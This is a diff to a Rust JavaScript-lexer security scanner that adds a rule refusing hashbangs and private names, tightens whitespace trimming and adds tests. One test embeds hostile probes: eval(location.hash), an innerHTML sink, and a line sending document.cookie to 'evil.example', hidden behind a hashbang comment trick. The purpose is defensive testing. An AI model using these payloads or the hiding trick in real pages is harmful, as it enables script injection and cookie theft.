@@ -55,28 +55,59 @@
 //!
 //! **What the lexer assumes, and why JavaScript cannot read the text differently.** The scan
 //! is only as good as its split of the source into code, strings and comments, so the
-//! scripts keep to a surface on which that split has one answer:
-//! - Lines end only at `\n`: `\r`, U+2028 and U+2029, which JavaScript also ends a line at,
-//!   are refused anywhere ([`R_LINE`]).
-//! - Outside strings and comments there is only printable ASCII and tabs ([`R_CHAR`]): no
-//!   other white space, no format characters, no non-ASCII identifier. No backslash
-//!   ([`R_BACKSLASH`]), no backtick ([`R_TEMPLATE`]), and no `<!--` or `-->`, which a classic
-//!   script reads as a line comment (Annex B), even inside a comment ([`R_HTML_COMMENT`]).
-//! - A string is `'…'` or `"…"` closed on its own line, and does not end in a backslash (a
-//!   line continuation) ([`R_UNTERMINATED`]).
-//! - A `/` outside a string or comment is refused ([`R_SLASH`]) unless it is `//` or `/*`,
-//!   except on a pinned line, which a reviewer has read as a whole. Whether a `/` starts a
-//!   regular expression or divides is the one thing a JavaScript lexer decides from the
-//!   grammar; with no such `/` off the pinned lines, the scan never has to guess.
-//! - A pinned line is matched only where the line starts in code (not inside a block
-//!   comment) and must end in code: it may not open a comment, string or regular expression
-//!   it does not close ([`R_PINNED_LINE`]). The rule that finds its regular expressions only
-//!   decides what on that exact, reviewed text is blanked.
+//! scripts keep to a surface on which that split has one answer. Every construct in the
+//! ECMAScript lexical grammar (with Annex B) that begins a comment or a literal, or changes
+//! how the text after it is read, and what the scan does with it (tests in brackets):
+//! - Hashbang `#!` at the start of the file (a comment to the end of the line): refused, as
+//!   is any `#` in code ([`R_HASH`]; `a_hashbang_or_private_name_is_refused`, which prepends
+//!   it to each script, also after a BOM, spaces or blank lines, where JavaScript reads no
+//!   hashbang and fails to parse).
+//! - Private names `#x`: refused with the hashbang ([`R_HASH`]; same test).
+//! - `//` line comment: read as JavaScript does, to the end of the line
+//!   (`comments_strings_and_comparisons_pass`).
+//! - `/* … */` comment: as JavaScript does, to the next `*/`, across lines
+//!   (`comments_strings_and_comparisons_pass`, `a_pinned_line_must_end_in_code`).
+//! - HTML-like comments `<!--` and `-->` (Annex B; a line comment in a classic script):
+//!   refused anywhere outside a string, in comments too ([`R_HTML_COMMENT`];
+//!   `code_cannot_hide_from_the_lexer`).
+//! - String literals `'…'` and `"…"`: as JavaScript does, but each must close on its own line
+//!   ([`R_UNTERMINATED`]; `code_cannot_hide_from_the_lexer`). An escaped quote is skipped as
+//!   JavaScript skips it.
+//! - Line continuation (a backslash before a line end, inside a string): refused
+//!   ([`R_UNTERMINATED`]; `code_cannot_hide_from_the_lexer`).
+//! - Template literals: refused ([`R_TEMPLATE`]; `the_scan_finds_each_forbidden_construct`).
+//! - Regular-expression literals, divisions and `/=`: a `/` that opens no comment is refused
+//!   ([`R_SLASH`]) except on a pinned line, where the reviewed text is lexed as a unit
+//!   (`code_cannot_hide_from_the_lexer`, `the_scan_finds_each_forbidden_construct`,
+//!   `a_pinned_line_must_end_in_code`, `every_pinned_line_appears_its_count`).
+//! - Unicode escapes in identifiers (`\u0065`, `\u{65}`): refused, as is any backslash in
+//!   code ([`R_BACKSLASH`]; `the_scan_finds_each_forbidden_construct`).
+//! - Line terminators: `\n` as JavaScript; `\r`, U+2028 and U+2029 refused anywhere, strings
+//!   and comments included ([`R_LINE`]; `code_cannot_hide_from_the_lexer`).
+//! - White space other than space and tab (VT, FF, NBSP, U+FEFF/BOM, the Zs spaces) and
+//!   non-ASCII identifiers: refused outside strings and comments, so code is printable
+//!   ASCII and tabs only ([`R_CHAR`]; `code_cannot_hide_from_the_lexer`,
+//!   `a_hashbang_or_private_name_is_refused`). A pinned line is matched after trimming only
+//!   spaces and tabs (`a_nel_before_a_pinned_line_is_refused`).
+//! - Numeric literals (`1e-9`, `0x1F`, `1_000`, `1n`, `.5`): read as JavaScript reads them;
+//!   none can hold a quote, `/`, `#` or `\`, so none changes the state
+//!   (`comments_strings_and_comparisons_pass`).
+//! - Other punctuators (`?.`, `=>`, `...`, `**` …): none begins a comment or literal; `?.`
+//!   ends in `.`, so a member after it is checked as one.
+//! - The bytes themselves: code is ASCII, so any ASCII-compatible decoding (the pages are
+//!   UTF-8) reads it the same; no byte of a non-ASCII character in a string or comment
+//!   decodes to a line terminator in UTF-8 or windows-1252.
 //!
 //! Given those, the only ways to open or close a string or comment are a quote, `//`, `/*`
 //! and `*/`, and the scan and JavaScript read each the same way: a quote outside a comment
 //! opens a string that ends at the same quote on that line; `//` runs to the end of the
 //! line; `/*` runs to the next `*/`; and no other character can change the state.
+//!
+//! Pinned lines are not skipped: every check (identifiers, forbidden words and members,
+//! globals, pins) runs over them as over any line. Only one thing on them is taken on trust,
+//! the reviewer's reading of each `/` as a regular expression or a division; a pinned line
+//! is matched only where the line starts in code and must end in code, leaving no comment,
+//! string or regular expression open ([`R_PINNED_LINE`]).
 //!
 //! What the scan cannot guarantee, in plain words:
 //! - It is a hand-written lexer, not a JavaScript parser. The surface above is chosen so the
@@ -120,6 +151,7 @@ const R_PINNED_LINE: &str = "pinned-line";
 const R_SLASH: &str = "slash";
 const R_CHAR: &str = "character";
 const R_HTML_COMMENT: &str = "html-comment";
+const R_HASH: &str = "hash";
 const R_LINE: &str = "line-terminator";
 
 /// Identifiers no shipped script may use anywhere (variable, member or key), with why.
@@ -795,7 +827,9 @@ fn lex(src: &str, pinned: &[(&str, usize)]) -> Lexed {
     let mut start = 0;
     for line in src.split('\n') {
         let end = start + line.len();
-        let body = line.trim_start();
+        // Only the white space this lexer allows in code: a `trim_start` would also drop
+        // characters (NEL, NBSP …) that JavaScript does not accept there.
+        let body = line.trim_start_matches([' ', '\t']);
         let k = if in_block {
             None
         } else {
@@ -970,6 +1004,16 @@ fn lex_line(
                     return true;
                 }
                 i = j + 1;
+            }
+            b'#' => {
+                // A hashbang (`#!` at the very start, a comment to JavaScript) or a private
+                // name: neither is in the scripts, and a hashbang would hide its line.
+                lx.problems.push((
+                    Some(i),
+                    R_HASH,
+                    "a `#` outside a string or comment (a hashbang or a private name)".into(),
+                ));
+                i += 1;
             }
             b'\t' | b' '..=b'~' => {
                 if c == b'<' || c == b'-' {
@@ -1911,6 +1955,62 @@ mod tests {
         }
     }
 
+    /// The reviewer's three hashbang probes, prepended to each real script: at byte 0 (a
+    /// hashbang, which JavaScript reads as a comment, hiding the `/*` the scan would see),
+    /// after a BOM (decoders drop it, so still a hashbang), and after spaces or blank lines
+    /// (no hashbang: a syntax error). Each is refused by `#`, and no count changes.
+    #[test]
+    fn a_hashbang_or_private_name_is_refused() {
+        let probes = [
+            "#! /*\nvar q = document.getElementById(\"x\"); q.innerHTML = location.hash; \
+             eval(location.hash);\n// */\n",
+            "#!/*\nwindow.location.assign(\"https://evil.example/\" + document.cookie);\n*/\n",
+            "#! /*\nglobalThis.PWNED = eval(\"1+1\");\n// */\n",
+        ];
+        for (x, clean) in SCRIPTS {
+            for probe in probes {
+                for lead in ["", "\u{feff}", "  ", "\n\n", "\t"] {
+                    let p = script_problems(x, &format!("{lead}{probe}{clean}"));
+                    assert!(
+                        p.iter().any(|m| m.contains(&format!("[{R_HASH}]"))),
+                        "{}: {lead:?}{probe:?}: {p:?}",
+                        x.name
+                    );
+                    if lead == "\u{feff}" {
+                        assert!(p.iter().any(|m| m.contains(&format!("[{R_CHAR}]"))));
+                    }
+                    let whole = format!("{}: [", x.name);
+                    assert!(!p.iter().any(|m| m.starts_with(&whole)), "{p:?}");
+                }
+            }
+            // A private name, in a class the scripts never declare.
+            let p = script_problems(x, &format!("{clean}\nclass A {{ #x = 1; }}\n"));
+            assert!(
+                p.iter().any(|m| m.contains(&format!("[{R_HASH}]"))),
+                "{p:?}"
+            );
+        }
+    }
+
+    /// A pinned line is matched after trimming spaces and tabs only: a NEL (which JavaScript
+    /// refuses in code) before one is not trimmed away, and is refused.
+    #[test]
+    fn a_nel_before_a_pinned_line_is_refused() {
+        let src = super::super::LIB.replacen("  var SLUG = ", "  \u{85}var SLUG = ", 1);
+        assert_ne!(src, super::super::LIB);
+        let p = script_problems(&LIB_JS, &src);
+        assert!(
+            p.iter().any(|m| m.contains(&format!("[{R_CHAR}]"))),
+            "{p:?}"
+        );
+        assert!(p
+            .iter()
+            .any(|m| m.starts_with(&format!("lib.js: [{R_PINNED_LINE}]"))));
+        // A tab is trimmed like a space.
+        let src = super::super::LIB.replacen("  var SLUG = ", "\tvar SLUG = ", 1);
+        assert_eq!(script_problems(&LIB_JS, &src), Vec::<String>::new());
+    }
+
     /// A pinned line must leave the lexer in code: one that opens a comment, a string or a
     /// regular expression it does not close is refused, and the next line is lexed as code.
     #[test]
@@ -1947,7 +2047,10 @@ mod tests {
     fn every_pinned_line_appears_its_count() {
         for (x, src) in SCRIPTS {
             for (text, n) in x.lines {
-                let found = src.lines().filter(|l| l.trim_start() == *text).count();
+                let found = src
+                    .lines()
+                    .filter(|l| l.trim_start_matches([' ', '\t']) == *text)
+                    .count();
                 assert_eq!(found, *n, "{}: {text:?}", x.name);
             }
         }
@@ -1963,7 +2066,8 @@ mod tests {
             "{clean}\n// innerHTML, location, eval( and a.href = s are never used; a / b\n\
              /* document.write(s) */\nvar note = \"no innerHTML, location or eval here\";\n\
              function retrieval(x) {{ return x.count == 1 && R[x] === 2 && slots[x] = 3; }}\n\
-             var path = \"a/b <!-- c --> \u{2212}\" + 'd/e';\n/* a\n b / c\n*/\n"
+             var path = \"a/b <!-- c --> \u{2212} #!\" + 'd/e'; // #! x\n/* a\n b / c\n*/\n\
+             var n = 0x1F + 1_000 + 1e-9 + .5 + 2 ** 3, big = 1n, o = n?.toFixed;\n"
         );
         assert_eq!(script_problems(&RESEARCH_JS, &ok), Vec::<String>::new());
     }
